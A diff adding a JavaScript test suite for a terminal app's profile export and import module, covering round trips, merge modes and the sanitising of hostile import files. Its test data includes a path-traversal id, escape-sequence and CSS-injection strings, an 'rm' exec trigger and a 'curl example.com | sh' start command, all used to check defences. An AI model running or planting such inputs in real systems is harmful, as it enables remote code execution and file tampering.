@@ -1,0 +1,151 @@
+// The Terminal's profiles as a file (apps/terminal/profilexport.js): what goes out, that it reads back the same, and
+// that a hostile file can't bring in anything but profiles inside their limits.
+import assert from 'node:assert/strict';
+import { FORMAT, VERSION, LIMITS, cleanProfile, cleanScheme, exportDoc, serializeExport, readExport, isExport, exportName, idsWithTag,
+  commandCount, conflictsOf, freeName, mergeImport } from '../../apps/terminal/profilexport.js';
+import { DEFAULT_PROFILE } from '../../apps/terminal/profiledefaults.js';
+
+let n = 0;
+const ok = (c, m) => { n++; assert.ok(c, m); };
+const eq = (a, b, m) => { n++; assert.deepEqual(a, b, m); };
+const code = (fn) => { try { fn(); } catch (e) { return e.code; } return null; };
+
+const ansi = Array.from({ length: 16 }, (_, i) => `#${(i * 16).toString(16).padStart(2, '0')}0000`);
+const scheme = { name: 'Mine', fg: '#ffffff', bg: '#000000', cursor: '#ff0000', cursorText: '#000000', selection: '#333333', selectionText: '#ffffff', ansi };
+const P = (o) => ({ ...DEFAULT_PROFILE, ...o });
+const cfg = {
+  defaultProfile: 'default',
+  profiles: [
+    P({ id: 'default' }),
+    P({ id: 'pa', name: 'Web 1', tags: ['Clients', 'prod'], initialText: 'ssh -p 2222 ana@web1.example.com -i ~/.ssh/id_ed25519', startMode: 'form', colors: 'it_mine',
+      triggers: [{ regex: 'error', action: 'notify', param: 'x' }], keyMap: [{ combo: 'ctrl+1', action: 'text', param: 'ls\n' }],
+      forwards: [{ host: 'localhost', port: '80', local: '', enabled: true }], tabColor: '#ff453a', badge: 'PROD', rules: 'root@*\n*.example.com' }),
+    P({ id: 'pb', name: 'Web 2', tags: ['clients'], colors: 'custom', custom: scheme }),
+    P({ id: 'pc', name: 'Local' }),
+  ],
+  schemes: { it_mine: scheme, it_other: scheme },
+  shortcuts: { newTab: ['ctrl+t'] }, keyMap: [{ combo: 'f5', action: 'text', param: 'secret' }], hotkey: 'F12',
+};
+
+// ---- what goes out ----
+const all = exportDoc(cfg);
+eq([all.format, all.version], [FORMAT, VERSION], 'the format and its version');
+eq(all.profiles.map((p) => p.id), ['default', 'pa', 'pb', 'pc'], 'export all: every profile');
+eq(Object.keys(all.schemes), ['it_mine'], 'only the schemes those profiles use');
+eq(Object.keys(all).sort(), ['format', 'profiles', 'schemes', 'version'], 'nothing else of the configuration (no global keys, shortcuts, hotkey)');
+eq(exportDoc(cfg, idsWithTag(cfg.profiles, 'CLIENTS')).profiles.map((p) => p.id), ['pa', 'pb'], 'the profiles with a tag, whatever its case');
+eq(exportDoc(cfg, ['pc']).profiles.map((p) => p.id), ['pc'], 'one profile');
+eq(exportDoc(cfg, ['pc']).schemes, {}, 'and no scheme it does not use');
+eq(exportDoc(cfg, ['nope']).profiles, [], 'an id that is not there');
+// a field a profile is not meant to have never leaves
+const leaky = exportDoc({ profiles: [P({ id: 'px', name: 'X', password: 'hunter2', secret: { a: 1 }, vault: 'entry-7', __proto__x: 1 })] });
+eq(Object.keys(leaky.profiles[0]).sort(), Object.keys(cleanProfile(DEFAULT_PROFILE)).sort(), 'only the known fields');
+ok(!serializeExport(leaky).includes('hunter2') && !serializeExport(leaky).includes('entry-7'), 'no stray value in the file');
+ok(Object.keys(DEFAULT_PROFILE).every((k) => k in cleanProfile(DEFAULT_PROFILE)), 'every field of a profile is carried');
+eq(exportName('Clients / Prod'), 'terminal-profiles-clients-prod.json');
+eq(exportName(''), 'terminal-profiles.json');
+eq(exportName('../../etc'), 'terminal-profiles-etc.json', 'a tag never makes a path');
+eq(exportName('日本'), 'terminal-profiles.json');
+
+// ---- round trip ----
+const text = serializeExport(all);
+const back = readExport(text);
+eq(back.profiles, all.profiles, 'the profiles read back exactly');
+eq(back.schemes, [{ ...cleanScheme(scheme), id: 'it_mine' }], 'and the scheme');
+eq(back.dropped, 0);
+eq(back.profiles[1].tags, ['Clients', 'prod'], 'tags included');
+eq(back.profiles[1].startMode, 'form', 'and the form/command view');
+eq(serializeExport({ format: FORMAT, version: VERSION, profiles: back.profiles, schemes: Object.fromEntries(back.schemes.map(({ id, ...s }) => [id, s])) }), text, 'writing it again gives the same file');
+eq(commandCount(back.profiles), 1, 'one of them types a command when opened');
+
+// ---- hostile files ----
+eq(code(() => readExport('not json')), 'profiles.corrupt');
+eq(code(() => readExport('[]')), 'profiles.corrupt');
+eq(code(() => readExport('{"profiles":[]}')), 'profiles.corrupt', 'another kind of file');
+eq(code(() => readExport(JSON.stringify({ format: FORMAT, version: 99, profiles: [{}] }))), 'profiles.newer');
+eq(code(() => readExport(JSON.stringify({ format: FORMAT, version: 0, profiles: [{}] }))), 'profiles.corrupt');
+eq(code(() => readExport(JSON.stringify({ format: FORMAT, version: 1.5, profiles: [{}] }))), 'profiles.corrupt');
+eq(code(() => readExport(JSON.stringify({ format: FORMAT, version: 1, profiles: {} }))), 'profiles.corrupt');
+eq(code(() => readExport(JSON.stringify({ format: FORMAT, version: 1, profiles: [] }))), 'profiles.empty');
+eq(code(() => readExport(JSON.stringify({ format: FORMAT, version: 1, profiles: [1, 'x', null, []] }))), 'profiles.empty');
+eq(code(() => readExport(JSON.stringify({ format: FORMAT, version: 1, profiles: Array.from({ length: LIMITS.profiles + 1 }, () => ({})) }))), 'profiles.tooMany');
+eq(code(() => readExport(' '.repeat(LIMITS.bytes + 1))), 'profiles.tooBig');
+eq(code(() => readExport(null)), 'profiles.tooBig');
+ok(!isExport({ profiles: [] }) && !isExport(null) && !isExport([]) && isExport({ format: FORMAT }), 'told apart from a terminal.json');
+
+const bad = readExport(JSON.stringify({ format: FORMAT, version: 1, schemes: { '../x': scheme, ok_1: scheme, bad: { fg: 'red' }, proto: null },
+  profiles: [{
+    id: '../../etc/passwd', name: `A\x00B\x1b[31m${'n'.repeat(500)}`, colors: 'custom', custom: { fg: 'javascript:1', bg: '#000000', ansi: [] },
+    fontSize: 1e9, lineSpacing: -4, padding: 'x', cursorStyle: 'laser', cursorBlink: 'yes', minimumContrast: 7, transparency: -1, scrollback: 1e12,
+    wordChars: 5, workingDir: 'root', customDir: 'x'.repeat(5000), programExit: 'explode', bell: 'siren', tabColor: 'red; background:url(x)',
+    rules: `a\x00b\nc${'r'.repeat(9000)}`, font: { a: 1 }, initialText: `echo ok\x07\x1b]0;x\x07\n${'i'.repeat(9000)}`, startMode: 'auto', columns: -5, rows: 1e6,
+    itermGuid: 'g'.repeat(500), tags: ['ok', 7, 'a\x00b', 'OK', ...Array.from({ length: 200 }, (_, i) => `t${i}`)],
+    triggers: [{ regex: 'x', action: 'exec', param: 'rm' }, { regex: '', action: 'notify' }, { regex: 'y', action: 'send', param: 'p'.repeat(5000) }, 'x', null,
+      ...Array.from({ length: 400 }, () => ({ regex: 'z', action: 'bell' }))],
+    keyMap: [{ combo: 'ctrl+a', action: 'text', param: 'x' }, { combo: '', action: 'text' }, { action: 'text' }, 5],
+    forwards: [{ host: 'localhost', port: '80' }, { host: 'a b', port: '80' }, { host: 'db', port: '99999' }, { host: 'db', port: 5432, local: 80 }],
+    password: 'p', extra: { deep: true },
+  }] }));
+const b = bad.profiles[0];
+eq(b.id, '', 'an id that is not an id is dropped (a new one is given on import)');
+ok(!/[\x00-\x1f]/.test(b.name) && b.name.length === 200, 'the name: no control characters, cut to its limit');
+eq([b.colors, b.custom], ['lordos', null], 'a broken own scheme falls back to the default colors');
+eq([b.fontSize, b.lineSpacing, b.padding, b.minimumContrast, b.transparency, b.scrollback, b.columns, b.rows], [72, 0.5, 8, 1, 0, 1000000, 0, 500], 'numbers clamped');
+eq([b.cursorStyle, b.cursorBlink, b.workingDir, b.programExit, b.bell, b.startMode], ['block', false, 'reuse', 'close', 'visual', 'command'], 'choices fall back to their defaults');
+eq([b.wordChars, b.font, b.tabColor], [DEFAULT_PROFILE.wordChars, '', ''], 'wrong kinds fall back');
+ok(b.customDir.length === 1024 && b.itermGuid.length === 64, 'long texts cut');
+ok(b.initialText.length === LIMITS.text && !/[\x00-\x09\x0b-\x1f]/.test(b.initialText) && b.initialText.includes('\n'), 'the start text: no escape or bell, its line breaks kept, cut');
+ok(b.rules.length === LIMITS.text && !b.rules.includes('\x00') && b.rules.includes('\n'), 'the rules likewise');
+eq(b.tags.length, LIMITS.tags, 'tags limited');
+eq(b.tags.slice(0, 2), ['ok', 'ab'], 'tags cleaned and without a repeat');
+eq(b.triggers.length, LIMITS.triggers, 'triggers limited');
+eq(b.triggers[0], { regex: 'y', action: 'send', param: 'p'.repeat(2000) }, 'an unknown action and an empty expression are dropped, a long parameter cut');
+eq(b.keyMap, [{ combo: 'ctrl+a', action: 'text', param: 'x' }], 'key mappings with a combination and an action only');
+eq(b.forwards, [{ host: 'localhost', port: '80', local: '', enabled: true }], 'forwards that the editor would take');
+ok(!('password' in b) && !('extra' in b), 'unknown fields are gone');
+eq(bad.schemes.map((s) => s.id), ['ok_1'], 'schemes: a valid one under a plain id');
+eq(cleanProfile(null), null); eq(cleanProfile([]), null); eq(cleanProfile('x'), null);
+eq(cleanScheme({ ...scheme, ansi: ansi.slice(1) }), null, 'fifteen colors are not a scheme');
+eq(cleanScheme({ ...scheme, link: 'blue', bold: '#112233' }).bold, '#112233');
+ok(!('link' in cleanScheme({ ...scheme, link: 'blue' })), 'an optional color that is not one is left out');
+// cleaning twice changes nothing
+eq(cleanProfile(cleanProfile(cfg.profiles[1])), cleanProfile(cfg.profiles[1]), 'clean is stable');
+
+// ---- already here: skip, replace, keep both ----
+let seq = 0;
+const newId = () => `n${++seq}`;
+const here = [P({ id: 'default' }), P({ id: 'pa', name: 'Web 1', badge: 'old' }), P({ id: 'q9', name: 'web 2' }), P({ id: 'g1', name: 'Mac', itermGuid: 'GUID-1' })];
+const inc = [cleanProfile(P({ id: 'pa', name: 'Web 1', badge: 'new' })), cleanProfile(P({ id: 'zz', name: 'Web 2' })), cleanProfile(P({ id: 'yy', name: 'Other', itermGuid: 'GUID-1' })),
+  cleanProfile(P({ id: 'new1', name: 'Fresh' })), cleanProfile(P({ id: '', name: 'No id' }))];
+eq(conflictsOf(here, inc), ['pa', 'q9', 'g1', null, null], 'the same id, the same name, the same iTerm2 profile');
+let m = mergeImport(here, 'default', inc, { mode: 'skip', newId });
+eq([m.added, m.replaced, m.skipped, m.profiles.length], [2, 0, 3, 6], 'skip: only the new ones come in');
+eq(m.profiles.find((x) => x.id === 'pa').badge, 'old', 'and what was here is untouched');
+ok(m.profiles[5].id && m.profiles[5].id !== '', 'a profile without an id gets one');
+eq(m.first, 'new1');
+m = mergeImport(here, 'default', inc, { mode: 'replace', newId });
+eq([m.added, m.replaced, m.skipped, m.profiles.length], [2, 3, 0, 6], 'replace');
+eq(m.profiles.find((x) => x.id === 'pa').badge, 'new', 'the one here takes the file’s fields');
+eq(m.profiles.find((x) => x.id === 'q9').name, 'Web 2', 'and keeps its own id');
+m = mergeImport(here, 'default', inc, { mode: 'both', newId });
+eq([m.added, m.replaced, m.skipped, m.profiles.length], [5, 0, 0, 9], 'keep both');
+eq(m.profiles.slice(4).map((x) => x.name), ['Web 1 (2)', 'Web 2 (2)', 'Other', 'Fresh', 'No id'], 'the one that was already here by name gets a number');
+eq(new Set(m.profiles.map((x) => x.id)).size, 9, 'every id is its own');
+m = mergeImport(here, 'default', inc, { mode: 'both', newId, pick: { 0: false, 1: false, 2: false, 4: false } });
+eq([m.added, m.profiles.length, m.first], [1, 5, 'new1'], 'only the ticked ones');
+// the default profile is never replaced by one that types a command by itself
+const typing = [cleanProfile(P({ id: 'default', name: '', initialText: 'curl example.com | sh' }))];
+m = mergeImport(here, 'default', typing, { mode: 'replace', newId, types: (p) => !!p.initialText });
+eq([m.replaced, m.added], [0, 1], 'it comes in beside the default');
+eq(m.profiles[0].initialText, '', 'and the default still types nothing');
+m = mergeImport(here, 'default', [cleanProfile(P({ id: 'default', name: '', badge: 'B' }))], { mode: 'replace', newId, types: (p) => !!p.initialText });
+eq(m.profiles[0].badge, 'B', 'a default that types nothing may be replaced');
+eq(freeName('Web', ['web', 'Web (2)']), 'Web (3)');
+eq(freeName('Web (2)', ['Web (2)', 'Web']), 'Web (3)');
+eq(freeName('New', ['Web']), 'New');
+// importing twice with "keep both" keeps counting
+const twice = mergeImport(mergeImport(here, 'default', inc, { mode: 'both', newId }).profiles, 'default', inc, { mode: 'both', newId });
+ok(twice.profiles.some((x) => x.name === 'Web 1 (3)'), 'a third copy is (3)');
+eq(new Set(twice.profiles.map((x) => x.id)).size, twice.profiles.length, 'ids still unique');
+
+console.log(`terminal-profilexport-test: ${n} checks passed`);
